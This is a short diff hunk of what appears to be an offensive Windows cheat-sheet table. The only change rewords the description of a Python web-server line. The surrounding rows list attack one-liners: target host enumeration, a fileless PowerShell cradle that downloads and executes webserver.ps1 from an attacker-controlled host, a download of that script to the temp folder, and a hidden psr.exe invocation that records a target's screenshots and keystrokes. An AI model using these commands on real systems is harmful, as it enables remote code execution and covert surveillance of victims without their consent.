@@ -9,7 +9,7 @@
 |---|---|
 |systeminfo\|findstr "Host OS Type"|basic target host enumeration|
 |Taskkill /F /IM Python.exe|stop remote process|
-|python -m http.server --bind 192.168.1.72 8080|start webserver in target machine in current directory|
+|python -m http.server --bind 192.168.1.72 8080|start webserver in current directory|
 |iex(iwr("http://192.168.1.72/webserver.ps1"))|download cmdlet to target machine and exec (fileless) **(*)**|
 |iwr -Uri http://192.168.1.72/webserver.ps1 -OutFile $env:tmp\webserver.ps1|download cmdlet to target machine **(*)**|
 |psr.exe /start /output %tmp%\screens.zip /sc 1 /gui 0|start recording target screenshots and keystrokes|
